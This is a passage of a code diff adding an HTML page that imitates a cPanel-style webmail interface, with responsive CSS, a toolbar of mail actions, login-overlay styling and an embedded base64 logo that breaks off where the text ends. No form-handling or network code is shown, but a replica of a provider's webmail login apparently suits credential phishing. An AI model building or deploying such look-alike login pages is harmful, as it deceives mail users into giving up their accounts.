+
+.cpanel-footer .copyright {
+    font-size: 12px;
+    font-weight: 600;
+    color: #3f4b5b;
+}
+
+.cpanel-footer .privacy {
+    font-size: 12px;
+    color: #3f4b5b;
+}
+
+/* Responsive */
+@media (max-width: 1200px) {
+    .app-layout {
+        grid-template-columns: 74px minmax(200px, 234px) minmax(0, 1fr);
+    }
+    .toolbar-email {
+        max-width: min(420px, 34vw);
+    }
+}
+
+@media (max-width: 900px) {
+    .app-layout {
+        grid-template-columns: 1fr;
+        grid-template-rows: auto auto auto 1fr;
+        max-height: none;
+        min-height: 100vh;
+        overflow-y: auto;
+    }
+    .app-top-toolbar {
+        grid-column: 1;
+        grid-row: 1;
+    }
+    .wm-nav-primary {
+        grid-column: 1;
+        grid-row: 2;
+        border-right: none;
+        border-bottom: 1px solid #002244;
+        max-height: none;
+        min-height: 0;
+    }
+    .wm-nav-scroll {
+        flex-direction: row;
+        flex-wrap: wrap;
+        justify-content: center;
+        align-content: flex-start;
+        gap: 0 4px;
+        max-height: 160px;
+        overflow-y: auto;
+        padding-bottom: 4px;
+    }
+    .wm-nav-logo-row {
+        width: 100%;
+        justify-content: center;
+    }
+    .wm-nav-spacer {
+        display: none;
+    }
+    .wm-nav-footer-block {
+        display: flex;
+        flex-direction: row;
+        flex-wrap: wrap;
+        justify-content: center;
+        gap: 2px;
+    }
+    .wm-folder-pane {
+        grid-column: 1;
+        grid-row: 3;
+        max-height: 220px;
+        border-right: none;
+        border-bottom: 1px solid #d4dce7;
+    }
+    .main-stage {
+        grid-column: 1;
+        grid-row: 4;
+        min-height: 70vh;
+    }
+    .login-overlay {
+        position: fixed;
+        inset: 0;
+        z-index: 2000;
+    }
+    .toolbar-email {
+        max-width: 100%;
+    }
+}
+
+@media (max-width: 768px) {
+    .login-container {
+        width: 92%;
+        padding: 6px 6px 0;
+    }
+    .webmail-wordmark {
+        font-size: 48px;
+    }
+    .webmail-lang-row {
+        margin-top: 36px;
+        gap: 6px;
+        font-size: 8px;
+    }
+    .cpanel-footer {
+        margin-top: 30px;
+    }
+}
+
+@media (max-width: 480px) {
+    .login-container {
+        width: 95%;
+        padding: 4px 4px 0;
+    }
+
+    .input-icon {
+        width: 32px;
+        min-width: 32px;
+    }
+}
+</style>
+</head>
+<body class="task-login action-none">
+<div class="app-layout">
+    <header class="app-top-toolbar mail-toolbar-horizontal" aria-label="Mail toolbar">
+        <nav class="mail-toolbar" aria-label="Toolbar">
+            <div class="toolbar-section toolbar-section-account">
+                <span id="toolbar-display-email" class="toolbar-email" title=""></span>
+                <button type="button" class="toolbar-icon-btn" aria-label="Account menu" onclick="return false;">
+                    <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><circle cx="12" cy="5" r="2"/><circle cx="12" cy="12" r="2"/><circle cx="12" cy="19" r="2"/></svg>
+                </button>
+            </div>
+            <span class="toolbar-vsep" aria-hidden="true"></span>
+            <div class="toolbar-section toolbar-section-tools">
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M5.5 3.5L5 20l4.5-4.5 3.3 6.5 2.15-1.1-3.05-6.4L20 9.5 5.5 3.5z"/></svg></span>
+                    <span class="toolbar-item-label">Select</span>
+                </a>
+                <a href="#" class="toolbar-item is-disabled" onclick="return false;" tabindex="-1" aria-disabled="true">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M20 2H4c-1.1 0-2 .9-2 2v14l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm0 12H7.17L5 14.17V4h15v10z"/><path d="M22 6v14H8.83l-2 2H22c1.1 0 2-.9 2-2V6h-2z" opacity=".45"/></svg></span>
+                    <span class="toolbar-item-label">Threads</span>
+                </a>
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><rect x="3" y="16" width="12" height="3" rx="1.5" opacity=".32"/><circle cx="16" cy="17.5" r="4"/><rect x="3" y="4" width="8" height="3" rx="1.5" opacity=".32"/><circle cx="12" cy="5.5" r="4"/><rect x="3" y="10" width="15" height="3" rx="1.5" opacity=".32"/><circle cx="19" cy="11.5" r="4"/></svg></span>
+                    <span class="toolbar-item-label">Options</span>
+                </a>
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M17.65 6.35A7.958 7.958 0 0012 4c-4.42 0-7.99 3.58-7.99 8s3.57 8 7.99 8c3.73 0 6.84-2.55 7.73-6h-2.08a5.99 5.99 0 01-5.65 4c-3.31 0-6-2.69-6-6s2.69-6 6-6c1.66 0 3.14.69 4.22 1.78L13 11h7V4l-2.35 2.35z"/></svg></span>
+                    <span class="toolbar-item-label">Refresh</span>
+                </a>
+            </div>
+            <span class="toolbar-vsep" aria-hidden="true"></span>
+            <div class="toolbar-section toolbar-section-msg">
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M10 9V5l-7 7 7 7v-4.1c5 0 8.5 1.6 11 5.1-1-5-4-10-11-11z"/></svg></span>
+                    <span class="toolbar-item-label">Reply</span>
+                </a>
+                <a href="#" class="toolbar-item has-caret" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M7 8V4L0 11l7 7v-4.1c5 0 8.5 1.6 11 5.1-1-5-4-10-11-11zm6 0V4l-7 7 7 7v-4.1c2 0 3.9.4 5.6 1.1l-1.8 1.8c-.8-.5-1.7-.9-2.8-1.1V8z"/></svg></span>
+                    <span class="toolbar-item-label">Reply all<span class="toolbar-caret">▼</span></span>
+                </a>
+                <a href="#" class="toolbar-item has-caret" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 8V4l8 8-8 8v-4c-6.07 0-11 1.66-11 7 0-5 5.93-11 11-11z"/></svg></span>
+                    <span class="toolbar-item-label">Forward<span class="toolbar-caret">▼</span></span>
+                </a>
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M6 19c0 1.1.9 2 2 2h8c1.1 0 2-.9 2-2V7H6v12zM19 4h-3.5l-1-1h-5l-1 1H5v2h14V4z"/></svg></span>
+                    <span class="toolbar-item-label">Delete</span>
+                </a>
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M20 2H10a2 2 0 0 0-2 2v2H4v2h2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V6h2V4h-4V4a2 2 0 0 0-2-2zm0 16H10V6h10v14z"/></svg></span>
+                    <span class="toolbar-item-label">Archive</span>
+                </a>
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="9.75" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M12 9.75c-.15 1.6.95 2.8 2.2 4-2.95-.65-4.05 2.15-4.3 5.85-.06.85.5 1.55 1.35 1.75.52.13 1.05-.06 1.35-.62.72-1.35.74-3.28-.72-6.53-.45-.85-.88-3.08-.88-4.45z"/></svg></span>
+                    <span class="toolbar-item-label">Junk</span>
+                </a>
+                <a href="#" class="toolbar-item" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M17.63 5.84C17.27 5.33 16.67 5 16 5L5 5.01C3.9 5.01 3 5.9 3 7v10c0 1.1.9 2 2 2h11c.67 0 1.27-.33 1.63-.84L22 12l-4.37-6.16z"/></svg></span>
+                    <span class="toolbar-item-label">Mark</span>
+                </a>
+                <a href="#" class="toolbar-item toolbar-item-more" onclick="return false;">
+                    <span class="toolbar-item-icon"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><circle cx="5" cy="12" r="2"/><circle cx="12" cy="12" r="2"/><circle cx="19" cy="12" r="2"/></svg></span>
+                    <span class="toolbar-item-label">More</span>
+                </a>
+            </div>
+        </nav>
+    </header>
+
+    <aside class="wm-nav-primary" aria-label="Webmail apps">
+        <div class="wm-nav-scroll">
+            <div class="wm-nav-logo-row">
+                <img class="wm-nav-logo-img" src="data:image/png;base64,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